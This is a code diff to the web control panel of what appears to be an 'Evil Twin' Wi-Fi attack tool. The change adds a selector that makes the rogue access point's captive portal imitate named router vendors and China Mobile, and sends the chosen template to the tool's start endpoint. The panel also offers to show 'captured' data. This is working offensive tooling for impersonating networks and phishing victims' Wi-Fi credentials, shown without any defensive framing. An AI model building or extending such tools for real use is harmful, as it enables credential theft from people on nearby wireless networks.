@@ -111,6 +111,17 @@ pre{background:#0d1117;border:1px solid #30363d;border-radius:6px;padding:10px;f
 <div class="card">
   <h2>Evil Twin (Verified) <span id="etBadge" class="badge off">idle</span></h2>
   <div class="row">
+    <label for="etTpl" style="font-size:12px;color:#8b949e;margin-right:6px">Portal style:</label>
+    <select id="etTpl" style="background:#0d1117;color:#e6edf3;border:1px solid #30363d;border-radius:6px;padding:6px 8px;font-size:12px;margin-right:6px">
+      <option value="auto">Auto (detect)</option>
+      <option value="generic">Generic (neutral)</option>
+      <option value="huawei">Huawei</option>
+      <option value="zte">ZTE</option>
+      <option value="tplink">TP-Link</option>
+      <option value="asus">ASUS</option>
+      <option value="vsol">VSOL</option>
+      <option value="chinamobile">China Mobile</option>
+    </select>
     <button class="r" onclick="startEt()">Start Evil Twin (selected AP)</button>
     <button class="g" onclick="stopEt()">Stop</button>
     <button class="g" onclick="showEtCaptured()">Show Captured</button>
@@ -327,7 +338,8 @@ async function startEt(){
   if(!n){alert('target not found');return}
   if(!n.ssid||!n.ssid.length){alert('Hidden SSID - Evil Twin ke liye SSID zaroori hai');return}
   if(!confirm('Evil Twin start? Repeater AP badal jayega aur upstream band rahega jab tak Stop na karein.'))return;
-  var r=await fetch('/api/cyber/et/start',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({ssid:n.ssid,bssid:n.bssid,channel:n.ch||1})});
+  var tpl=$('etTpl')?$('etTpl').value:'auto';
+  var r=await fetch('/api/cyber/et/start',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({ssid:n.ssid,bssid:n.bssid,channel:n.ch||1,template:tpl})});
   if(r.ok){$('etOut').textContent='Evil Twin started ('+n.ssid+').';pollEt();}
   else $('etOut').textContent='fail: '+await r.text();
 }
